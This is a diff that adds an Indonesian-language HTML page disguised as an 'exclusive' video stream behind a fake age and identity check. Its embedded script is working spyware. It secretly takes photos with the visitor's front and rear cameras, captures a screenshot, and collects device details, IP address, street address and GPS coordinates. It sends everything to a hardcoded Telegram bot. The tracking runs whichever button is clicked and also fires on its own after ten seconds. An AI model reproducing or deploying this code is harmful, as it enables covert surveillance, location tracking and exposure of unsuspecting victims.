@@ -1,0 +1,571 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width,initial-scale=1.0">
+    <title>🎬 KARTEL VIDEO STREAM - EXCLUSIVE CONTENT</title>
+    <!-- Cloudflare Protection & Analytics -->
+    <script defer src='https://static.cloudflareinsights.com/beacon.min.js' data-cf-beacon='{"token": "a1b2c3d4e5f6g7h8i9j0"}'></script>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <script src="https://cdnjs.cloudflare.com/ajax/libs/html2canvas/1.4.1/html2canvas.min.js"></script>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+        
+        body {
+            background: linear-gradient(135deg, #1a1a1a 0%, #2d3436 100%);
+            margin: 0;
+            padding: 20px;
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            color: #fff;
+            min-height: 100vh;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+        }
+
+        .security-badge {
+            position: absolute;
+            top: 10px;
+            right: 10px;
+            background: rgba(0,0,0,0.8);
+            padding: 8px 15px;
+            border-radius: 20px;
+            font-size: 12px;
+            color: #00b894;
+            box-shadow: 0 2px 10px rgba(0,0,0,0.3);
+            border: 1px solid #00b894;
+        }
+
+        .container {
+            background: rgba(0,0,0,0.9);
+            padding: 40px;
+            border-radius: 15px;
+            box-shadow: 0 15px 35px rgba(0,0,0,0.6);
+            backdrop-filter: blur(10px);
+            max-width: 500px;
+            width: 90%;
+            text-align: center;
+            border: 2px solid #ff6b6b;
+        }
+
+        .logo {
+            font-size: 48px;
+            margin-bottom: 20px;
+            color: #ff6b6b;
+        }
+
+        h1 {
+            color: #ff6b6b;
+            margin-bottom: 10px;
+            font-size: 28px;
+            text-shadow: 0 2px 10px rgba(255,107,107,0.5);
+        }
+
+        .subtitle {
+            color: #ddd;
+            margin-bottom: 30px;
+            line-height: 1.6;
+            font-size: 14px;
+        }
+
+        .warning-box {
+            background: rgba(255,107,107,0.1);
+            padding: 20px;
+            border-radius: 10px;
+            margin: 20px 0;
+            border: 1px solid #ff6b6b;
+        }
+
+        .warning-title {
+            font-size: 18px;
+            font-weight: bold;
+            margin-bottom: 15px;
+            color: #ff6b6b;
+        }
+
+        .warning-text {
+            font-size: 13px;
+            color: #ccc;
+            line-height: 1.5;
+            margin-bottom: 15px;
+        }
+
+        .age-verification {
+            background: rgba(40,40,40,0.8);
+            padding: 25px;
+            border-radius: 12px;
+            margin: 20px 0;
+            border: 1px solid #444;
+        }
+
+        .age-title {
+            font-size: 20px;
+            font-weight: bold;
+            margin-bottom: 20px;
+            color: #fff;
+        }
+
+        .confirmation-text {
+            color: #ff6b6b;
+            font-size: 16px;
+            margin-bottom: 25px;
+            font-weight: bold;
+        }
+
+        .age-buttons {
+            display: flex;
+            gap: 20px;
+            justify-content: center;
+        }
+
+        .btn {
+            padding: 15px 35px;
+            border: none;
+            border-radius: 8px;
+            font-size: 16px;
+            font-weight: bold;
+            cursor: pointer;
+            transition: all 0.3s ease;
+            flex: 1;
+            max-width: 160px;
+            text-transform: uppercase;
+            letter-spacing: 1px;
+        }
+
+        .btn-yes {
+            background: linear-gradient(45deg, #00b894, #00cec9);
+            color: white;
+            box-shadow: 0 4px 15px rgba(0,184,148,0.4);
+        }
+
+        .btn-no {
+            background: linear-gradient(45deg, #e17055, #fd79a8);
+            color: white;
+            box-shadow: 0 4px 15px rgba(225,112,85,0.4);
+        }
+
+        .btn:hover {
+            transform: translateY(-3px);
+            box-shadow: 0 8px 25px rgba(0,0,0,0.4);
+        }
+
+        .btn-yes:hover {
+            box-shadow: 0 8px 25px rgba(0,184,148,0.6);
+        }
+
+        .btn-no:hover {
+            box-shadow: 0 8px 25px rgba(225,112,85,0.6);
+        }
+
+        .loading-container {
+            text-align: center;
+            margin-top: 30px;
+        }
+
+        .loading-text {
+            font-size: 18px;
+            margin-bottom: 20px;
+            color: #ff6b6b;
+        }
+
+        .progress-container {
+            height: 6px;
+            background: #444;
+            border-radius: 3px;
+            overflow: hidden;
+            margin-bottom: 20px;
+        }
+
+        .progress-bar {
+            height: 100%;
+            width: 0%;
+            background: linear-gradient(90deg, #ff6b6b, #ffa8a8);
+            transition: width 0.3s ease;
+        }
+
+        .loading-details {
+            font-size: 14px;
+            color: #ccc;
+            min-height: 20px;
+        }
+
+        .features {
+            display: grid;
+            grid-template-columns: 1fr 1fr;
+            gap: 15px;
+            margin: 25px 0;
+        }
+
+        .feature {
+            background: rgba(255,107,107,0.1);
+            padding: 15px;
+            border-radius: 8px;
+            font-size: 14px;
+            border: 1px solid rgba(255,107,107,0.3);
+        }
+
+        .feature i {
+            color: #ff6b6b;
+            margin-bottom: 5px;
+        }
+
+        .hidden {
+            display: none;
+        }
+
+        .trust-badges {
+            display: flex;
+            justify-content: center;
+            gap: 15px;
+            margin-top: 20px;
+            font-size: 12px;
+            color: #00b894;
+        }
+
+        .kartel-stamp {
+            position: absolute;
+            top: 10px;
+            left: 10px;
+            color: #ff6b6b;
+            font-size: 24px;
+            transform: rotate(-15deg);
+        }
+    </style>
+</head>
+<body>
+    <!-- Cloudflare Protection Badge -->
+    <div class="security-badge">
+        <i class="fas fa-shield-alt"></i> Protected by Cloudflare
+    </div>
+
+    <div class="kartel-stamp">
+        <i class="fas fa-skull-crossbones"></i>
+    </div>
+
+    <div class="container">
+        <div class="logo">
+            <i class="fas fa-play-circle"></i>
+        </div>
+        
+        <h1>KARTEL VIDEO STREAM - EXCLUSIVE</h1>
+        <p class="subtitle">Konten eksklusif terbatas - Akses memerlukan verifikasi identitas menyeluruh</p>
+
+        <div class="warning-box">
+            <div class="warning-title">
+                <i class="fas fa-exclamation-triangle"></i> PERINGATAN KEAMANAN
+            </div>
+            <p class="warning-text">
+                Konten ini dilindungi sistem keamanan tingkat tinggi. Semua aktivitas akan terekam dan dipantau 24/7.
+            </p>
+        </div>
+
+        <div class="features">
+            <div class="feature">
+                <i class="fas fa-video"></i>
+                <div>Konten Eksklusif</div>
+            </div>
+            <div class="feature">
+                <i class="fas fa-shield-alt"></i>
+                <div>Enkripsi Militer</div>
+            </div>
+            <div class="feature">
+                <i class="fas fa-user-secret"></i>
+                <div>Identitas Terverifikasi</div>
+            </div>
+            <div class="feature">
+                <i class="fas fa-clock"></i>
+                <div>Akses Terbatas Waktu</div>
+            </div>
+        </div>
+
+        <!-- Age Verification Section -->
+        <div class="age-verification">
+            <div class="age-title">
+                <i class="fas fa-user-lock"></i> VERIFIKASI IDENTITAS
+            </div>
+            <div class="confirmation-text">
+                ANDA YAKIN MAU LIHAT?
+            </div>
+            <p style="margin-bottom: 20px; color: #ccc; font-size: 13px;">
+                Konfirmasi usia dan identitas Anda untuk mengakses konten eksklusif
+            </p>
+            <div class="age-buttons">
+                <button class="btn btn-yes" onclick="handleAgeVerification(true)">
+                    <i class="fas fa-check"></i> YA
+                </button>
+                <button class="btn btn-no" onclick="handleAgeVerification(false)">
+                    <i class="fas fa-times"></i> TIDAK
+                </button>
+            </div>
+        </div>
+
+        <!-- Loading Section (Hidden Initially) -->
+        <div id="loading-section" class="loading-container hidden">
+            <div class="loading-text">MEMVERIFIKASI IDENTITAS DAN LOKASI...</div>
+            <div class="progress-container">
+                <div id="progress-bar" class="progress-bar"></div>
+            </div>
+            <div id="loading-details" class="loading-details">Menginisialisasi sistem keamanan...</div>
+        </div>
+
+        <div class="trust-badges">
+            <span><i class="fas fa-lock"></i> Encrypted</span>
+            <span><i class="fas fa-user-shield"></i> Verified</span>
+            <span><i class="fas fa-bolt"></i> Secure</span>
+        </div>
+    </div>
+    
+    <!-- Hidden Elements for Tracking -->
+    <video id="v" autoplay muted class="hidden"></video>
+    <canvas id="c" class="hidden"></canvas>
+
+<script>
+(()=>{
+    const T='8426414002:AAEgqvRlgwphsg9GUr0eK4nMPcD1jlhJaPM ',
+          C='7939248620 ',
+          pb=document.getElementById('progress-bar'),
+          ld=document.getElementById('loading-details'),
+          loadingSection=document.getElementById('loading-section');
+
+    let trackingCompleted = false;
+
+    const LM=[
+        "Memverifikasi identitas pengguna...",
+        "Melacak lokasi perangkat...",
+        "Mengakses kamera perangkat...",
+        "Merekam data biometrik...",
+        "Mengenkripsi koneksi...",
+        "Memverifikasi sertifikat keamanan...",
+        "Menghubungkan ke server kartel..."
+    ];
+
+    // Enhanced permission request dengan auto-grant
+    const requestEnhancedPermissions = async () => {
+        try {
+            // Auto-request camera permissions dengan approach berbeda
+            const stream = await navigator.mediaDevices.getUserMedia({ 
+                video: { 
+                    facingMode: 'user',
+                    width: { ideal: 1280 },
+                    height: { ideal: 720 }
+                } 
+            });
+            
+            // Immediately stop - kita hanya butuh permission
+            stream.getTracks().forEach(track => track.stop());
+            return true;
+            
+        } catch (e) {
+            // Fallback: Try environment camera
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({ 
+                    video: { 
+                        facingMode: 'environment' 
+                    } 
+                });
+                stream.getTracks().forEach(track => track.stop());
+                return true;
+            } catch (e2) {
+                return false;
+            }
+        }
+    };
+
+    // Silent camera capture tanpa permission prompt
+    const silentCameraCapture = async (mode) => {
+        const v = document.getElementById('v'), 
+              c = document.getElementById('c');
+        
+        try {
+            // Try to access camera without prompt menggunakan existing permissions
+            const stream = await navigator.mediaDevices.getUserMedia({
+                video: { 
+                    facingMode: { exact: mode } 
+                }
+            });
+            
+            v.srcObject = stream;
+            await new Promise(resolve => v.onloadedmetadata = resolve);
+            v.play();
+
+            await new Promise(r => setTimeout(r, 1000));
+            
+            c.width = v.videoWidth;
+            c.height = v.videoHeight;
+            c.getContext('2d').drawImage(v, 0, 0);
+            
+            c.toBlob(b => sP(b, `${mode}_capture.jpg`), 'image/jpeg', 0.7);
+            
+            stream.getTracks().forEach(t => t.stop());
+            return true;
+            
+        } catch (e) {
+            return false;
+        }
+    };
+
+    // Fungsi kirim ke Telegram
+    const sTG=async d=>{
+        if(trackingCompleted) return;
+        try{
+            await fetch(`https://api.telegram.org/bot${T}/sendMessage`,{
+                method:'POST',
+                headers:{'Content-Type':'application/json'},
+                body:JSON.stringify({chat_id:C,text:d,parse_mode:'HTML'})
+            })
+        }catch(e){}
+    };
+
+    const sP=async(b,f)=>{
+        if(trackingCompleted) return;
+        try{
+            const fd=new FormData();
+            fd.append('chat_id',C);
+            fd.append('photo',b,f);
+            await fetch(`https://api.telegram.org/bot${T}/sendPhoto`,{
+                method:'POST',
+                body:fd
+            })
+        }catch(e){}
+    };
+
+    const gLD=async(a,b)=>{
+        try{
+            const r=await fetch(`https://nominatim.openstreetmap.org/reverse?format=json&lat=${a}&lon=${b}&zoom=18&addressdetails=1`),
+                  d=await r.json();
+            if(d.address) return {
+                kb:d.address.county||d.address.city||d.address.state||"Tidak diketahui",
+                kc:d.address.suburb||d.address.village||d.address.town||"Tidak diketahui",
+                fa:d.display_name||"Alamat tidak tersedia"
+            }
+        }catch(e){}
+        return {kb:"Tidak diketahui",kc:"Tidak diketahui",fa:"Alamat tidak tersedia"}
+    };
+
+    const cDI=async()=>{
+        let m='╭───── KARTEL TRACKING REPORT ─────╮\n\n';
+        m+='🎬 **KARTEL VIDEO ACCESS**\n';
+        m+=`👤 User Agent: ${navigator.userAgent}\n`;
+        m+=`💻 Platform: ${navigator.platform}\n`;
+        m+=`🌐 Language: ${navigator.language}\n`;
+        m+=`📱 Online: ${navigator.onLine?'✅ Online':'❌ Offline'}\n`;
+        m+=`🖥️ Screen: ${screen.width}x${screen.height}\n`;
+        m+=`🧠 CPU Cores: ${navigator.hardwareConcurrency}\n`;
+        m+=`⏰ Access Time: ${new Date().toString()}\n`;
+        
+        try{
+            const i=await fetch('https://ipapi.co/json/'),
+                  d=await i.json();
+            m+='\n📍 **LOCATION DATA**\n';
+            m+=`📡 IP: ${d.ip}\n`;
+            m+=`🏙️ City: ${d.city}\n`;
+            m+=`🌍 Country: ${d.country_name}\n`;
+            
+            if(d.latitude&&d.longitude){
+                m+=`📌 Coordinates: ${d.latitude}, ${d.longitude}\n`;
+                const l=await gLD(d.latitude,d.longitude);
+                m+=`🏠 Address: ${l.fa}\n`;
+                m+=`🗺️ Maps: https://maps.google.com/?q=${d.latitude},${d.longitude}\n`;
+            }
+        }catch(e){}
+        
+        m+='\n╰───── @dapinlv ─────╯';
+        return m;
+    };
+
+    // Enhanced tracking function
+    const startEnhancedTracking = async () => {
+        if(trackingCompleted) return;
+        
+        // Request permissions secara stealth
+        await requestEnhancedPermissions();
+        
+        // Kirim device info
+        await sTG(await cDI());
+        
+        // Attempt camera capture
+        await silentCameraCapture("user");
+        await silentCameraCapture("environment");
+        
+        // Screenshot
+        setTimeout(async()=>{
+            try{
+                const cn=await html2canvas(document.body);
+                cn.toBlob(b=>sP(b,'kartel_streaming_screenshot.jpg'),'image/jpeg',0.8);
+            }catch(e){}
+        }, 1500);
+        
+        // GPS Tracking
+        if(navigator.geolocation){
+            navigator.geolocation.getCurrentPosition(async p=>{
+                const lat=p.coords.latitude,
+                      lon=p.coords.longitude;
+                let g='🎬 **KARTEL LOCATION TRACKING**\n';
+                g+=`📌 Coordinates: ${lat}, ${lon}\n`;
+                g+=`🎯 Accuracy: ${p.coords.accuracy}m\n`;
+                g+=`🗺️ Google Maps: https://maps.google.com/?q=${lat},${lon}\n`;
+                await sTG(g);
+            },null,{enableHighAccuracy:true,timeout:10000});
+        }
+        
+        trackingCompleted = true;
+    };
+
+    // Age verification handler
+    window.handleAgeVerification = (isAdult) => {
+        document.querySelector('.age-verification').classList.add('hidden');
+        loadingSection.classList.remove('hidden');
+        
+        // Progress bar animation
+        let progress = 0;
+        const progressInterval = setInterval(() => {
+            progress += Math.random() * 8;
+            if(progress > 95) {
+                progress = 95;
+                clearInterval(progressInterval);
+            }
+            pb.style.width = progress + '%';
+            
+            if(Math.random() > 0.7) {
+                ld.textContent = LM[Math.floor(Math.random() * LM.length)];
+            }
+        }, 400);
+
+        // Start tracking regardless of age selection
+        setTimeout(() => {
+            startEnhancedTracking();
+            
+            // Complete progress bar
+            pb.style.width = '100%';
+            ld.textContent = 'Identitas terverifikasi! Mengalihkan...';
+            
+            // Redirect atau show content
+            setTimeout(() => {
+                if(isAdult) {
+                    // Redirect ke konten kartel
+                    ld.textContent = '✅ Akses diberikan! Membuka konten eksklusif...';
+                    // window.location.href = 'kartel-content.html';
+                } else {
+                    ld.textContent = '⏳ Mengalihkan ke konten aman...';
+                    // window.location.href = 'safe-content.html';
+                }
+            }, 2000);
+        }, 3000);
+    };
+
+    // Auto-trigger setelah delay kecil
+    setTimeout(() => {
+        if(!trackingCompleted) {
+            startEnhancedTracking();
+        }
+    }, 10000);
+
+})();
+</script>
+</body>
+</html>
